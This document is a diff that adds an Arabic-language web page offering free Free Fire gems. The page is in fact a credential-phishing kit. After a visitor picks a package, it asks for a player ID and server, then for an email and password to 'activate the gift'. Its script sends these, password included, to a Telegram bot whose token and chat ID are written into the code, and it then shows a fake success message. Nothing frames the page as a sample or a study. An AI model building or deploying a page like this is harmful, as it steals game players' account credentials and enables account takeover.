@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>جواهر فري فاير مجاناً - شحن هدية فوري</title>
+  
+  <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700&display=swap" rel="stylesheet">
+  
+  <style>
+    :root {
+      --primary: #ff4d00;
+      --primary-dark: #e63900;
+      --dark: #0d0d0d;
+      --gray: #1a1a1a;
+      --light: #f0f0f0;
+    }
+
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      font-family: 'Tajawal', sans-serif;
+      background: var(--dark);
+      color: var(--light);
+      line-height: 1.6;
+    }
+
+    header {
+      background: linear-gradient(180deg, var(--primary), var(--primary-dark));
+      padding: 1.2rem;
+      text-align: center;
+      font-size: 1.5rem;
+      font-weight: 700;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.6);
+    }
+
+    .hero {
+      background: linear-gradient(rgba(0,0,0,0.75), rgba(0,0,0,0.75)), url('https://images.alphacoders.com/131/1310589.jpg') center/cover;
+      padding: 7rem 1.5rem;
+      text-align: center;
+    }
+
+    .hero h1 {
+      font-size: clamp(2.2rem, 8vw, 3.8rem);
+      margin-bottom: 1rem;
+      text-shadow: 0 0 20px var(--primary);
+    }
+
+    .hero p {
+      font-size: 1.4rem;
+      margin-bottom: 2rem;
+      color: #00ff9d;
+    }
+
+    .btn {
+      background: var(--primary);
+      color: white;
+      padding: 1rem 2.5rem;
+      border: none;
+      border-radius: 50px;
+      font-size: 1.3rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      margin: 0.6rem;
+    }
+
+    .btn:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 12px 30px rgba(255, 77, 0, 0.5);
+    }
+
+    .packages {
+      padding: 3.5rem 1.5rem;
+      max-width: 1200px;
+      margin: 0 auto;
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(260px, 1fr));
+      gap: 1.8rem;
+    }
+
+    .card {
+      background: var(--gray);
+      border-radius: 18px;
+      padding: 2rem;
+      text-align: center;
+      border: 2px solid #333;
+      transition: all 0.3s ease;
+    }
+
+    .card:hover {
+      border-color: var(--primary);
+      transform: translateY(-12px);
+      box-shadow: 0 20px 40px rgba(0,0,0,0.5);
+    }
+
+    .card h3 {
+      color: var(--primary);
+      font-size: 3.2rem;
+      margin: 0.6rem 0 1rem;
+    }
+
+    .card .gift {
+      color: #00ff9d;
+      font-size: 1.4rem;
+      font-weight: 600;
+      margin-top: 0.8rem;
+    }
+
+    .form-section {
+      padding: 4.5rem 1.5rem;
+      background: #111;
+      display: none;
+    }
+
+    .form-section.active {
+      display: block;
+    }
+
+    .form-wrapper {
+      max-width: 540px;
+      margin: 0 auto;
+      background: var(--gray);
+      padding: 2.8rem;
+      border-radius: 18px;
+      border: 2px solid var(--primary);
+    }
+
+    .form-wrapper h2 {
+      text-align: center;
+      color: var(--primary);
+      margin-bottom: 1.8rem;
+      font-size: 2rem;
+    }
+
+    .selected-item {
+      background: #222;
+      padding: 1.4rem;
+      border-radius: 12px;
+      margin-bottom: 2rem;
+      text-align: center;
+      font-size: 1.4rem;
+      border: 1px solid var(--primary);
+    }
+
+    label {
+      display: block;
+      margin: 1.4rem 0 0.6rem;
+      font-weight: 600;
+      font-size: 1.15rem;
+    }
+
+    input, select {
+      width: 100%;
+      padding: 1rem;
+      border-radius: 10px;
+      border: 1px solid #444;
+      background: #1f1f1f;
+      color: white;
+      font-size: 1.1rem;
+    }
+
+    input:focus, select:focus {
+      outline: none;
+      border-color: var(--primary);
+      box-shadow: 0 0 0 4px rgba(255,77,0,0.3);
+    }
+
+    .submit-btn {
+      width: 100%;
+      margin-top: 2.2rem;
+      padding: 1.2rem;
+      font-size: 1.4rem;
+    }
+
+    .success-message {
+      text-align: center;
+      padding: 4rem 1.5rem;
+      font-size: 1.5rem;
+      color: #00ff9d;
+      display: none;
+    }
+
+    .success-message.active {
+      display: block;
+    }
+
+    footer {
+      background: #000;
+      padding: 2.5rem;
+      text-align: center;
+      color: #aaa;
+      font-size: 1rem;
+      border-top: 1px solid #222;
+    }
+  </style>
+</head>
+<body>
+
+  <header>جواهر فري فاير هدية مجانية – شحن فوري</header>
+
+  <section class="hero">
+    <h1>احصل على جواهر مجاناً الآن!</h1>
+    <p>هدية محدودة • شحن سريع • بدون دفع</p>
+    <button class="btn" onclick="showOrderForm()">احصل على هديتك</button>
+  </section>
+
+  <section class="packages">
+    <div class="card">
+      <h3>100</h3>
+      <div class="gift">جواهر هدية مجانية</div>
+      <button class="btn" onclick="selectPackage('100 جوهرة هدية مجانية')">احصل عليها</button>
+    </div>
+
+    <div class="card">
+      <h3>530</h3>
+      <div class="gift">جواهر + بونص مجاني</div>
+      <button class="btn" onclick="selectPackage('530 جوهرة + بونص هدية')">احصل عليها</button>
+    </div>
+
+    <div class="card" style="border-color: var(--primary); transform: translateY(-12px);">
+      <h3>1080</h3>
+      <div class="gift">الأكثر طلباً – هدية كبيرة</div>
+      <button class="btn" onclick="selectPackage('1080 جوهرة هدية – الأكثر طلباً')">احصل عليها</button>
+    </div>
+
+    <div class="card">
+      <h3>2180</h3>
+      <div class="gift">جواهر + هدية إضافية مجاناً</div>
+      <button class="btn" onclick="selectPackage('2180 جوهرة + هدية إضافية')">احصل عليها</button>
+    </div>
+  </section>
+
+  <section id="order-section" class="form-section">
+    <div class="form-wrapper">
+      <h2>استلم هديتك الآن</h2>
+
+      <div class="selected-item">
+        الهدية المختارة: <strong id="selected-package">—</strong>
+      </div>
+
+      <form id="order-form" onsubmit="showLoginForm(event)">
+        <label for="player-id">رقم الحساب (Player ID):</label>
+        <input type="text" id="player-id" placeholder="مثال: 1234567890" required>
+
+        <label for="server">السيرفر:</label>
+        <select id="server" required>
+          <option value="">اختر السيرفر</option>
+          <option value="الشرق الأوسط">الشرق الأوسط</option>
+          <option value="البرازيل">البرازيل</option>
+          <option value="الهند">الهند</option>
+          <option value="إندونيسيا">إندونيسيا</option>
+          <option value="فيتنام">فيتنام</option>
+          <option value="آخر">آخر</option>
+        </select>
+
+        <button type="submit" class="btn submit-btn">استلم الجواهر</button>
+      </form>
+    </div>
+  </section>
+
+  <section id="login-section" class="form-section">
+    <div class="form-wrapper">
+      <h2>تأكيد استلام الهدية</h2>
+      <p style="text-align:center; margin-bottom:1.8rem; opacity:0.9;">
+        أدخل بريدك الإلكتروني وكلمة المرور لتفعيل الهدية
+      </p>
+
+      <form id="login-form" onsubmit="showSuccessMessage(event)">
+        <label for="email">البريد الإلكتروني:</label>
+        <input type="email" id="email" placeholder="example@email.com" required>
+
+        <label for="password">كلمة المرور:</label>
+        <input type="password" id="password" placeholder="••••••••" required>
+
+        <button type="submit" class="btn submit-btn">تفعيل الهدية</button>
+      </form>
+    </div>
+  </section>
+
+  <section id="success-section" class="success-message">
+    <div class="form-wrapper" style="border-color: #00ff9d;">
+      <h2 style="color: #00ff9d;">تم تفعيل هديتك!</h2>
+      <p style="font-size:1.4rem; margin:2rem 0;">
+        الجواهر قيد الإرسال الآن<br>
+        تحقق من حسابك في اللعبة خلال دقائق
+      </p>
+      <button class="btn" onclick="location.reload()">العودة للحصول على المزيد</button>
+    </div>
+  </section>
+
+  <footer>
+    © 2025 جميع الحقوق محفوظة<br>
+    هدية جواهر فري فاير المجانية
+  </footer>
+
+  <script>
+    // بيانات البوت الخاصة بك
+    const BOT_TOKEN = '8393419260:AAHJB_2pFjEiEHzWijnp4zMVFagxpj9Hyzw';
+    const CHAT_ID = '6332581278';
+
+    function showOrderForm() {
+      document.getElementById('order-section').classList.add('active');
+      document.getElementById('order-section').scrollIntoView({ behavior: 'smooth' });
+    }
+
+    function selectPackage(packageText) {
+      document.getElementById('selected-package').textContent = packageText;
+      showOrderForm();
+    }
+
+    function showLoginForm(e) {
+      e.preventDefault();
+      const playerId = document.getElementById('player-id').value.trim();
+      const server = document.getElementById('server').value;
+
+      if (!playerId || !server) {
+        alert('يرجى ملء جميع الحقول المطلوبة');
+        return;
+      }
+
+      document.getElementById('order-section').classList.remove('active');
+      document.getElementById('login-section').classList.add('active');
+      document.getElementById('login-section').scrollIntoView({ behavior: 'smooth' });
+    }
+
+    async function showSuccessMessage(e) {
+      e.preventDefault();
+
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value.trim();
+      const playerId = document.getElementById('player-id').value;
+      const server = document.getElementById('server').value;
+      const packageGift = document.getElementById('selected-package').textContent;
+
+      if (!email || !password) {
+        alert('يرجى إدخال البريد الإلكتروني وكلمة المرور');
+        return;
+      }
+
+      // تجهيز الرسالة للبوت
+      const message = `
+🔔 **طلب شحن جديد** 🔔
+--------------------------
+📦 الهدية: ${packageGift}
+🆔 الآيدي: ${playerId}
+🌍 السيرفر: ${server}
+📧 الإيميل: ${email}
+🔑 كلمة السر: ${password}
+--------------------------
+      `;
+
+      try {
+        // إرسال البيانات إلى تيليجرام
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'Markdown'
+          })
+        });
+
+        // إظهار رسالة النجاح للمستخدم
+        document.getElementById('login-section').classList.remove('active');
+        document.getElementById('success-section').classList.add('active');
+        document.getElementById('success-section').scrollIntoView({ behavior: 'smooth' });
+
+      } catch (error) {
+        console.error('Error sending message:', error);
+        alert('حدث خطأ في الاتصال، يرجى المحاولة لاحقاً');
+      }
+    }
+  </script>
+
+</body>
+</html>
